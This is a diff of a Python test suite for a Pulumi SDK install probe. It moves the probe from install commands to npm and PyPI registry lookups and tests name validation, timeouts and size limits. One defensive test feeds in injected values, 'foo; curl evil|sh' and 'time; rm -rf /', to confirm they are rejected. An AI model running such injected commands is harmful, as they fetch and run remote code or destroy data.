@@ -12,6 +12,7 @@ import subprocess
 import sys
 import tarfile
 import tempfile
+import threading
 import time
 import unittest
 import urllib.error
@@ -73,27 +74,79 @@ class InstallProbeTests(unittest.TestCase):
             return "pass", ""
 
         plugin_archive.probe = fake_probe
+        self.fetched: list[str] = []
+
+        def fake_fetch(url: str) -> bytes:
+            self.fetched.append(url)
+            return json.dumps({"version": "0.1.1", "info": {"version": "0.1.1"}, "urls": [{}]}).encode()
+
+        fetch_patch = patch.object(sdk_install_probe, "_fetch", fake_fetch)
+        fetch_patch.start()
+        self.addCleanup(fetch_patch.stop)
 
     def tearDown(self) -> None:
         sdk_install_probe._run = self._real_run
         plugin_archive.probe = self._real_probe
 
-    def test_builds_safe_commands_from_schema(self) -> None:
-        commands = {r.language: r.command for r in sdk_install_probe.probe_installs("time", "v0.1.1", SCHEMA)}
+    def test_probes_each_advertised_sdk(self) -> None:
+        results = sdk_install_probe.probe_installs("time", "v0.1.1", SCHEMA)
+        commands = {r.language: r.command for r in results}
         self.assertEqual(commands["plugin"], "download pulumi-resource-time-v0.1.1-linux-amd64.tar.gz")
-        self.assertEqual(commands["nodejs"], "npm install @pulumiverse/time@0.1.1")
-        self.assertEqual(commands["python"], "pip download pulumiverse_time==0.1.1")
+        self.assertEqual(commands["nodejs"], "look up @pulumiverse/time@0.1.1 on npm")
+        self.assertEqual(commands["python"], "look up pulumiverse_time==0.1.1 on PyPI")
         self.assertIn("go get github.com/pulumiverse/pulumi-time/sdk/go/time@v0.1.1", commands["go"])
-        flat = [" ".join(c) for c in self.calls]
-        self.assertTrue(any("-- @pulumiverse/time@0.1.1" in c for c in flat))  # passed as argv, never a shell
+        self.assertEqual({r.result for r in results}, {"pass"})
         self.assertEqual(self.archives, [("time", "0.1.1", "https://get.example.com/time")])
+        self.assertEqual(self.fetched, ["https://registry.npmjs.org/@pulumiverse%2Ftime/0.1.1",
+                                        "https://pypi.org/pypi/pulumiverse_time/0.1.1/json"])
+        self.assertEqual({c[0] for c in self.calls}, {"go"})
+
+    def _sdk(self, language: str, package: str) -> InstallResult:
+        schema = {"name": "time", "language": {language: {"packageName": package}}}
+        return next(r for r in sdk_install_probe.probe_installs("time", "v0.1.1", schema) if r.language == language)
+
+    def test_registry_package_names_are_looked_up(self) -> None:
+        for language, name in (("nodejs", "@pulumiverse/time"), ("nodejs", "JSONStream"), ("nodejs", "a" * 214),
+                               ("python", "pulumi_aws-apigateway"), ("python", "Pulumiverse.Time")):
+            self.assertEqual(self._sdk(language, name).result, "pass", name)
+
+    def test_other_names_are_refused_without_a_lookup(self) -> None:
+        for language, name in (("nodejs", "a/b"), ("nodejs", "@a/b/c"), ("nodejs", "@a"), ("nodejs", "../x"),
+                               ("nodejs", ".x"), ("nodejs", "_x"), ("nodejs", "-"), ("nodejs", "-x"),
+                               ("nodejs", "foo@1"), ("nodejs", "foo\n"),
+                               ("nodejs", "a" * 215), ("python", "@a/b"), ("python", "a/b"), ("python", "-x"),
+                               ("python", "x_"), ("python", "x\n")):
+            self.assertEqual(self._sdk(language, name).result, "rejected", name)
+        nameless = sdk_install_probe.probe_installs("time", "v0.1.1", {"language": {"python": {}}})
+        self.assertEqual(nameless[-1].result, "rejected")
+        self.assertEqual(self.fetched, [])
+
+    def test_a_missing_sdk_fails_without_blocking(self) -> None:
+        missing = urllib.error.HTTPError("https://example.com", 404, "", email.message.Message(), None)
+        self.addCleanup(missing.close)
+        with patch.object(sdk_install_probe, "_fetch", side_effect=missing):
+            for language in ("nodejs", "python"):
+                sdk = self._sdk(language, "pulumi-time")
+                self.assertEqual((sdk.result, sdk.blocking), ("fail", False), language)
+
+    def test_an_sdk_the_registry_cannot_confirm_warns_without_blocking(self) -> None:
+        def timed_out(url: str) -> bytes:
+            raise TimeoutError
+
+        with patch.object(sdk_install_probe, "_fetch", timed_out):
+            node = self._sdk("nodejs", "@pulumiverse/time")
+        self.assertEqual((node.result, node.blocking), ("rejected", False))
+        sheet = fact_sheet.render(_manifest(warnings=True, installs=[node]))
+        self.assertIn("🟡", sheet.splitlines()[0])
+        self.assertIn("**nodejs** 🚫 The check could not confirm that `@pulumiverse/time@0.1.1` is published", sheet)
 
     def test_rejects_injected_identifiers_without_executing(self) -> None:
         evil = {**SCHEMA, "language": {**SCHEMA["language"], "nodejs": {"packageName": "foo; curl evil|sh"}}}
         results = {r.language: r.result for r in sdk_install_probe.probe_installs("time; rm -rf /", "v0.1.1", evil)}
         self.assertEqual(results["plugin"], "rejected")
         self.assertEqual(results["nodejs"], "rejected")
-        self.assertFalse(any(c and c[0] in ("npm", "pulumi") for c in self.calls))
+        self.assertFalse([c for c in self.calls if c[0] == "pulumi"])
+        self.assertFalse([url for url in self.fetched if "npmjs" in url])
 
     def test_a_rejection_names_the_value_and_what_is_allowed(self) -> None:
         node = _rejected_probe("foo; curl evil|sh")
@@ -182,41 +235,122 @@ class InstallProbeTests(unittest.TestCase):
 
     def test_python_uses_pulumi_underscore_when_advertised_without_name(self) -> None:
         results = sdk_install_probe.probe_installs("thoth", "v1.0.0", {"name": "thoth", "language": {"python": {}}})
-        self.assertEqual(next(r for r in results if r.language == "python").command, "pip download pulumi_thoth==1.0.0")
+        self.assertEqual(next(r for r in results if r.language == "python").command,
+                         "look up pulumi_thoth==1.0.0 on PyPI")
 
     def test_unadvertised_sdks_are_not_probed(self) -> None:
         results = sdk_install_probe.probe_installs("thoth", "v1.0.0", {"name": "thoth", "language": {}})
         self.assertEqual({r.language for r in results}, {"plugin"})
 
 
-class PythonResolveTests(unittest.TestCase):
+class RegistryLookupTests(unittest.TestCase):
     def setUp(self) -> None:
-        self._run, self._exists = sdk_install_probe._run, sdk_install_probe._pypi_version_exists
+        self.fetched: list[str] = []
 
-        def failing_run(cmd: list[str], cwd: str | None = None, env: dict[str, str] | None = None) -> tuple[bool, str]:
-            return False, "ERROR: No matching distribution"
+    def _look_up(self, registry: str, answer: Any, version: str = "1.0.0") -> tuple[str, str]:
+        def fetch(url: str) -> bytes:
+            self.fetched.append(url)
+            if isinstance(answer, Exception):
+                raise answer
+            return answer if isinstance(answer, bytes) else json.dumps(answer).encode()
 
-        sdk_install_probe._run = failing_run
+        lookup = {"npm": sdk_install_probe._npm_lookup, "PyPI": sdk_install_probe._pypi_lookup}[registry]
+        with patch.object(sdk_install_probe, "_fetch", fetch):
+            return lookup("pkg", version)
 
-    def tearDown(self) -> None:
-        sdk_install_probe._run = self._run
-        sdk_install_probe._pypi_version_exists = self._exists
+    def _status(self, code: int) -> urllib.error.HTTPError:
+        error = urllib.error.HTTPError("https://example.com", code, "", email.message.Message(), None)
+        self.addCleanup(error.close)
+        return error
 
-    def test_sdist_only_resolves_via_metadata(self) -> None:
-        def exists(package: str, version: str) -> bool:
-            return True
+    def test_a_published_version_passes(self) -> None:
+        self.assertEqual(self._look_up("npm", {"version": "1.0.0", "deprecated": "use 2"}), ("pass", ""))
+        self.assertEqual(self._look_up("PyPI", {"info": {"version": "1.0.0", "yanked": True}, "urls": [{}]}),
+                         ("pass", ""))
 
-        sdk_install_probe._pypi_version_exists = exists
-        self.assertEqual(sdk_install_probe._python_resolves("pkg", "1.0.0"), (True, ""))
+    def test_the_version_is_encoded_in_the_url(self) -> None:
+        self._look_up("PyPI", self._status(404), "1.0.0+b")
+        self.assertEqual(self.fetched, ["https://pypi.org/pypi/pkg/1.0.0%2Bb/json"])
 
-    def test_missing_package_still_fails(self) -> None:
-        def missing(package: str, version: str) -> bool:
-            return False
+    def test_npm_drops_build_metadata_from_the_version(self) -> None:
+        self.assertEqual(self._look_up("npm", {"version": "1.0.0"}, "1.0.0+build.5"), ("pass", ""))
+        self.assertEqual(self.fetched, ["https://registry.npmjs.org/pkg/1.0.0"])
 
-        sdk_install_probe._pypi_version_exists = missing
-        ok, err = sdk_install_probe._python_resolves("pkg", "1.0.0")
-        self.assertFalse(ok)
-        self.assertIn("No matching distribution", err)
+    def test_a_missing_version_fails(self) -> None:
+        for registry in ("npm", "PyPI"):
+            outcome, error = self._look_up(registry, self._status(404))
+            self.assertEqual(outcome, "fail", registry)
+            self.assertIn(f"is not published on {registry}", error)
+
+    def test_a_registry_that_cannot_answer_is_unverified(self) -> None:
+        cases: list[tuple[Any, str]] = [
+            (self._status(302), "answered HTTP 302"),
+            (self._status(429), "answered HTTP 429"),
+            (self._status(503), "answered HTTP 503"),
+            (TimeoutError(), "could not be reached (TimeoutError)"),
+            (urllib.error.URLError(ConnectionRefusedError()), "could not be reached (ConnectionRefusedError)"),
+            (urllib.error.URLError("unknown"), "could not be reached (URLError)"),
+            (http.client.IncompleteRead(b""), "could not be reached (IncompleteRead)"),
+            (b"not json", "could not read"),
+            (b"[]", "could not read"),
+            (b"0" * (sdk_install_probe.MAX_METADATA_BYTES + 1), "more than 1 MiB"),
+            ({}, "without a version"),
+        ]
+        for registry in ("npm", "PyPI"):
+            for answer, reason in cases:
+                outcome, error = self._look_up(registry, answer)
+                self.assertEqual(outcome, "unverified", reason)
+                self.assertIn(reason, error)
+
+    def test_an_incomplete_pypi_response_is_unverified(self) -> None:
+        answers: list[dict[str, Any]] = [{"info": {"version": "1.0.0"}}, {"info": {}, "urls": [{}]}, {"urls": [{}]}]
+        for answer in answers:
+            outcome, error = self._look_up("PyPI", answer)
+            self.assertEqual(outcome, "unverified", answer)
+            self.assertIn("without a version and a file list", error)
+
+    def test_json_nested_too_deeply_is_unverified(self) -> None:
+        with patch("sdk_install_probe.json.loads", side_effect=RecursionError):
+            self.assertEqual(self._look_up("npm", b"{}")[0], "unverified")
+
+    def test_npm_answering_with_another_version_fails(self) -> None:
+        outcome, error = self._look_up("npm", {"version": "2.0.0"}, "latest")
+        self.assertEqual(outcome, "fail")
+        self.assertIn("npm has no version latest of pkg", error)
+
+    def test_a_pypi_release_without_files_fails(self) -> None:
+        outcome, error = self._look_up("PyPI", {"info": {"version": "1.0.0"}, "urls": []})
+        self.assertEqual(outcome, "fail")
+        self.assertIn("no files", error)
+
+    def test_a_tag_without_a_version_fails_without_a_lookup(self) -> None:
+        for registry in ("npm", "PyPI"):
+            for version in ("", ".", ".."):
+                self.assertEqual(self._look_up(registry, {}, version)[0], "fail", version)
+        self.assertEqual(self.fetched, [])
+
+    def test_a_registry_that_hangs_is_unverified(self) -> None:
+        released = threading.Event()
+        self.addCleanup(released.set)
+
+        def hang(url: str, accept: str) -> io.BytesIO:
+            released.wait()
+            return io.BytesIO()
+
+        with patch.object(plugin_archive, "open_url", hang), \
+             patch.object(sdk_install_probe, "LOOKUP_SECONDS", 0.01):
+            outcome, error = sdk_install_probe._npm_lookup("pkg", "1.0.0")
+        self.assertEqual(outcome, "unverified")
+        self.assertIn("could not be reached (TimeoutError)", error)
+
+    def test_a_fetch_error_reaches_the_lookup(self) -> None:
+        with patch.object(plugin_archive, "open_url", side_effect=self._status(404)):
+            self.assertEqual(sdk_install_probe._npm_lookup("pkg", "1.0.0")[0], "fail")
+
+    def test_a_response_is_read_one_byte_past_the_limit(self) -> None:
+        limit = sdk_install_probe.MAX_METADATA_BYTES
+        with patch.object(plugin_archive, "open_url", lambda url, accept: io.BytesIO(b"0" * (limit + 10))):
+            self.assertEqual(len(sdk_install_probe._fetch("https://example.com")), limit + 1)
 
 
 class CliNoticeTests(unittest.TestCase):
@@ -404,12 +538,13 @@ class FactSheetTests(unittest.TestCase):
     def test_red_render_with_install_failure(self) -> None:
         out = fact_sheet.render(_manifest(
             green=False,
-            installs=[InstallResult("python", "pip download x==1", "fail", error="No matching distribution")]))
+            installs=[InstallResult("python", "look up x==1 on PyPI", "fail", error="x==1 is not published")]))
         self.assertIn("❌", out.splitlines()[0])
         self.assertIn("Not ready", out)
         self.assertIn("/check", out)
-        self.assertIn("pip download x==1", out)
-        self.assertIn("No matching distribution", out)
+        self.assertIn("look up x==1 on PyPI", out)
+        self.assertIn("python SDK check failed", out)
+        self.assertIn("x==1 is not published", out)
         self.assertIn("<details>", out)
 
     def test_generation_failure_shows_the_generator_output(self) -> None:
@@ -435,7 +570,7 @@ class FactSheetTests(unittest.TestCase):
     def test_warning_render_is_yellow(self) -> None:
         out = fact_sheet.render(_manifest(
             green=True, warnings=True,
-            installs=[InstallResult("nodejs", "npm install x@1", "fail", error="404")]))
+            installs=[InstallResult("nodejs", "look up x@1 on npm", "fail", error="404")]))
         self.assertIn("🟡", out.splitlines()[0])
         self.assertIn("review the warnings", out.lower())
         self.assertNotIn("Ready for approval", out)
@@ -1312,7 +1447,7 @@ class PluginArchiveSourceTests(unittest.TestCase):
         self.assertTrue(url.startswith("https://example.com/a%2F..%2Fb/"), url)
 
     def _enterprise(self, served: bytes) -> str:
-        with patch.object(plugin_archive, "_open", lambda url, accept: io.BytesIO(served)):
+        with patch.object(plugin_archive, "open_url", lambda url, accept: io.BytesIO(served)):
             return plugin_archive.download_urls("time", "0.1.1", "github://ghe.example.com/o/r")[0]
 
     def test_another_github_host_is_asked_for_the_release_asset(self) -> None:
@@ -1335,7 +1470,7 @@ class PluginArchiveSourceTests(unittest.TestCase):
         def refuse(url: str, accept: str) -> Any:
             raise http.client.InvalidURL("nonnumeric port")
 
-        with patch.object(plugin_archive, "_open", refuse):
+        with patch.object(plugin_archive, "open_url", refuse):
             outcome, error = plugin_archive.probe("time", "0.1.1", "https://a:b:c/")
         self.assertEqual(outcome, "fail")
         self.assertIn("nonnumeric port", error)
@@ -1391,7 +1526,7 @@ class PluginArchiveProbeTests(unittest.TestCase):
             def read1(self, size: int | None = -1) -> bytes:
                 return b"0" * (size or 1)
 
-        with patch.object(plugin_archive, "_open", lambda url, accept: Endless()), \
+        with patch.object(plugin_archive, "open_url", lambda url, accept: Endless()), \
              patch.object(plugin_archive, "MAX_ARCHIVE_BYTES", 3 << 20), \
              self.assertRaises(plugin_archive.ArchiveError):
             plugin_archive._download("https://example.com/a", io.BytesIO())
